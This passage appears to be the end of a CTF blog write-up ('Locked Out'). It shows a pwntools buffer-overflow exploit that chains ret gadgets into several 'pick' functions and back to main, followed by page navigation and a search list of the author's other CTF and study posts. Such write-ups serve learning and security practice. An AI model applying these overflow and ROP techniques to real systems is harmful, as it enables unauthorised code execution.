+<span class="line"></span>
+<span class="line"><span style="color:#E6EDF3">payload </span><span style="color:#FF7B72">=</span><span style="color:#FF7B72"> b</span><span style="color:#A5D6FF">'A'</span><span style="color:#FF7B72"> *</span><span style="color:#E6EDF3"> offset</span></span>
+<span class="line"><span style="color:#E6EDF3">payload </span><span style="color:#FF7B72">+=</span><span style="color:#E6EDF3"> ret </span><span style="color:#FF7B72">+</span><span style="color:#E6EDF3"> p64(pick3)</span></span>
+<span class="line"><span style="color:#E6EDF3">payload </span><span style="color:#FF7B72">+=</span><span style="color:#E6EDF3"> ret </span><span style="color:#FF7B72">+</span><span style="color:#E6EDF3"> p64(pick5)</span></span>
+<span class="line"><span style="color:#E6EDF3">payload </span><span style="color:#FF7B72">+=</span><span style="color:#E6EDF3"> ret </span><span style="color:#FF7B72">+</span><span style="color:#E6EDF3"> p64(pick4)</span></span>
+<span class="line"><span style="color:#E6EDF3">payload </span><span style="color:#FF7B72">+=</span><span style="color:#E6EDF3"> ret </span><span style="color:#FF7B72">+</span><span style="color:#E6EDF3"> p64(pick1)</span></span>
+<span class="line"><span style="color:#E6EDF3">payload </span><span style="color:#FF7B72">+=</span><span style="color:#E6EDF3"> ret </span><span style="color:#FF7B72">+</span><span style="color:#E6EDF3"> p64(pick2)</span></span>
+<span class="line"><span style="color:#E6EDF3">payload </span><span style="color:#FF7B72">+=</span><span style="color:#E6EDF3"> ret </span><span style="color:#FF7B72">+</span><span style="color:#E6EDF3"> p64(main)</span></span>
+<span class="line"></span>
+<span class="line"></span>
+<span class="line"><span style="color:#E6EDF3">io.recvuntil(</span><span style="color:#FF7B72">b</span><span style="color:#A5D6FF">'How do you open a lock with no key?</span><span style="color:#FF7B72">\n</span><span style="color:#A5D6FF">'</span><span style="color:#E6EDF3">)</span></span>
+<span class="line"><span style="color:#E6EDF3">io.sendline(payload)</span></span>
+<span class="line"><span style="color:#E6EDF3">io.recvuntil(</span><span style="color:#FF7B72">b</span><span style="color:#A5D6FF">'How do you open a lock with no key?</span><span style="color:#FF7B72">\n</span><span style="color:#A5D6FF">'</span><span style="color:#E6EDF3">)</span></span>
+<span class="line"><span style="color:#E6EDF3">io.sendline(</span><span style="color:#FF7B72">b</span><span style="color:#A5D6FF">''</span><span style="color:#E6EDF3">)</span></span>
+<span class="line"><span style="color:#E6EDF3">io.interactive()</span></span></code></pre>  </article> </div> <aside class="article-body-rail"> <nav class="article-toc" aria-label="On this page" data-article-toc-panel><h2>On this page</h2><ul class="article-toc-list"><li><a href="#locked-out" data-article-toc-link="locked-out">Locked Out</a></li><li class="article-toc-subheading"><a href="#desc" data-article-toc-link="desc">Desc:</a></li><li class="article-toc-subheading"><a href="#solution" data-article-toc-link="solution">Solution</a></li></ul></nav> </aside> </div> <nav class="article-pager" aria-label="Article navigation"> <a class="article-pager-link article-pager-previous" href="/2026/10/24/rsa-notes/"> <span>Newer article</span> <strong>← rsa-notes</strong> </a> <a class="article-pager-link article-pager-next" href="/2025/05/01/Nowruz-1404/"> <span>Older article</span> <strong>Nowruz-1404 →</strong> </a> </nav> <a class="article-back article-back-bottom" href="/writing/"> <span aria-hidden="true">←</span> Back to Writing
+</a> </div>  </main> <footer class="wrap footer"> <span>kyvrtseu</span> <a href="https://github.com/WhitePaper233/yukina" rel="noreferrer">Built on Yukina’s MIT-licensed foundation</a> </footer> <dialog id="site-search" aria-labelledby="search-title"> <div class="dialog-head"> <h2 id="search-title">Search hikki の blog</h2> <form method="dialog"><button type="submit">Close</button></form> </div> <label class="sr-only" for="site-query">Search writing and study materials</label> <input class="hub-filter-control" id="site-query" type="search" placeholder="Search writing and study materials"> <ul class="search-results"> <li data-result data-terms="{&#34;title&#34;:&#34;apoorvctf&#34;,&#34;description&#34;:&#34;the question is about aes-ecb plaintext recovery. it is a cryptographic attack that exploits the weaknesses of the ecb mode.&#34;,&#34;href&#34;:&#34;/2025/03/05/apoorvctf/&#34;,&#34;kind&#34;:&#34;ctf writeup&#34;,&#34;category&#34;:&#34;writeup&#34;,&#34;tags&#34;:[&#34;ctf&#34;,&#34;aes-ecb&#34;]}">  <a href="/2025/03/05/ApoorvCTF/">ApoorvCTF</a> <small>CTF writeup</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;nowruz-1404&#34;,&#34;description&#34;:&#34;nowruz 1404 is an online jeopardy-style capture the flag competition organized by the flagmotori team. i played this ctf under re:un10n team and got 10th place. this writeup will cover the crypto challenges only.&#34;,&#34;href&#34;:&#34;/2025/05/01/nowruz-1404/&#34;,&#34;kind&#34;:&#34;ctf writeup&#34;,&#34;tags&#34;:[&#34;ctf&#34;,&#34;predicting python urandom&#34;,&#34;rsa&#34;]}">  <a href="/2025/05/01/Nowruz-1404/">Nowruz-1404</a> <small>CTF writeup</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;cryptohack&#34;,&#34;href&#34;:&#34;/2024/12/23/cryptohack/&#34;,&#34;kind&#34;:&#34;writing&#34;,&#34;category&#34;:&#34;notes&#34;,&#34;tags&#34;:[&#34;cryptohack&#34;]}">  <a href="/2024/12/23/Cryptohack/">CryptoHack</a> <small>Writing</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;pwn - rop (deadface ctf 2025)&#34;,&#34;description&#34;:&#34;i will make a slight change on how the article will be. instead of one ctf per article, i will make one challenge per article. this will ensure to ease my future writeup reference.&#34;,&#34;href&#34;:&#34;/2025/10/26/pwn1-deadface2025/&#34;,&#34;kind&#34;:&#34;ctf writeup&#34;,&#34;category&#34;:&#34;writeup&#34;,&#34;tags&#34;:[&#34;ctf&#34;,&#34;rop&#34;,&#34;ret2libc&#34;]}">  <a href="/2025/10/26/pwn1-deadface2025/">PWN - ROP (Deadface CTF 2025)</a> <small>CTF writeup</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;wargamesmy 2024&#34;,&#34;description&#34;:&#34;writeup for the challenges that i solved in wargames.my 2024. this is my first time participating in wmgy and we solved some solvable challenges.&#34;,&#34;href&#34;:&#34;/2024/12/30/wargamesmy-2024/&#34;,&#34;kind&#34;:&#34;ctf writeup&#34;,&#34;category&#34;:&#34;writeup&#34;,&#34;tags&#34;:[&#34;ctf&#34;]}">  <a href="/2024/12/30/wargamesMY-2024/">WargamesMY 2024</a> <small>CTF writeup</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;rsa-notes&#34;,&#34;description&#34;:&#34;a practical reference for recognizing a weakness, choosing an attack, and checking the result.&#34;,&#34;href&#34;:&#34;/2026/10/24/rsa-notes/&#34;,&#34;kind&#34;:&#34;writing&#34;,&#34;category&#34;:&#34;notes&#34;,&#34;tags&#34;:[&#34;rsa&#34;,&#34;crypto&#34;]}">  <a href="/2026/10/24/rsa-notes/">rsa-notes</a> <small>Writing</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;computer forensics&#34;,&#34;description&#34;:&#34;exam-preparation notes for ccsb5223 computer forensics, session 1 of 3. covers digital forensics foundations and law, the first responder sop, the investigation methodology, digital evidence, policies, ethics and tools, and data acquisition. built only from the lecture slides supplied for this session.&#34;,&#34;href&#34;:&#34;/study/computer-forensics/&#34;,&#34;kind&#34;:&#34;study bundle · unverified&#34;,&#34;category&#34;:&#34;cybersecurity&#34;}">  <a href="/study/computer-forensics/">Computer Forensics</a> <small>Study bundle · unverified</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;information security management&#34;,&#34;description&#34;:&#34;exam-preparation notes for ccsb4122 information security management. covers laws and ethics, security policy, frameworks and models, seta programmes, contingency planning, incident response, bia, bcp and drp, plus a supplementary chapter on risk management and audit. past papers are answered interactively where the pdfs could be read.&#34;,&#34;href&#34;:&#34;/study/information-security-management/&#34;,&#34;kind&#34;:&#34;study bundle · unverified&#34;,&#34;category&#34;:&#34;cybersecurity&#34;}">  <a href="/study/information-security-management/">Information Security Management</a> <small>Study bundle · unverified</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;malware analysis&#34;,&#34;description&#34;:&#34;exam-preparation notes for ccsb5213 malware analysis. covers malware types and lab setup, files and virtual memory, the pe format and rva, windows apis, packers, persistence, network communication, injection, hooking and rootkits, analysis workflow and classification, maldocs and scripting malware, plus the labs and six past papers answered interactively.&#34;,&#34;href&#34;:&#34;/study/malware-analysis/&#34;,&#34;kind&#34;:&#34;study bundle · unverified&#34;,&#34;category&#34;:&#34;cybersecurity&#34;}">  <a href="/study/malware-analysis/">Malware Analysis</a> <small>Study bundle · unverified</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;network security&#34;,&#34;description&#34;:&#34;exam-preparation notes for ccsb3123 network security. covers security concepts, web and transport-layer security (tls, ssh), e-mail and dns security, ipsec, network attacks, firewalls, ids and ips, network access control, wireless and mobile security, and cloud security. past papers are answered interactively where the pdfs could be read.&#34;,&#34;href&#34;:&#34;/study/network-security/&#34;,&#34;kind&#34;:&#34;study bundle · unverified&#34;,&#34;category&#34;:&#34;cybersecurity&#34;}">  <a href="/study/network-security/">Network Security</a> <small>Study bundle · unverified</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;software security&#34;,&#34;description&#34;:&#34;exam-preparation notes for ccsb5113 software security. covers security pillars and touchpoints, secure sdlc and owasp samm, input validation and sql injection, static analysis, buffer overflow, broken access control, exception handling and broken authentication. past papers are answered interactively where the pdfs could be read.&#34;,&#34;href&#34;:&#34;/study/software-security/&#34;,&#34;kind&#34;:&#34;study bundle · unverified&#34;,&#34;category&#34;:&#34;cybersecurity&#34;}">  <a href="/study/software-security/">Software Security</a> <small>Study bundle · unverified</small>  </li><li data-result data-terms="{&#34;title&#34;:&#34;technology entrepreneurship&#34;,&#34;description&#34;:&#34;final-exam preparation for cgeb4123 technology entrepreneurship, based on byers, dorf and nelson's technology ventures and the lecturer's exam briefing. covers entrepreneurship and capital, opportunities and innovation, the business model canvas and value proposition canvas, the six forces, marketing and the chasm, licensing and sources of capital, with interactive mcqs and section b case practice.&#34;,&#34;href&#34;:&#34;/study/technology-entrepreneurship/&#34;,&#34;kind&#34;:&#34;study bundle · unverified&#34;,&#34;category&#34;:&#34;entrepreneurship&#34;}">  <a href="/study/technology-entrepreneurship/">Technology Entrepreneurship</a> <small>Study bundle · unverified</small>  </li> </ul> <p id="search-empty" role="status" hidden>No matching results.</p> </dialog> <script type="module" src="/_astro/PrototypeLayout.astro_astro_type_script_index_0_lang.XxEhAqQu.js"></script> </body> </html>
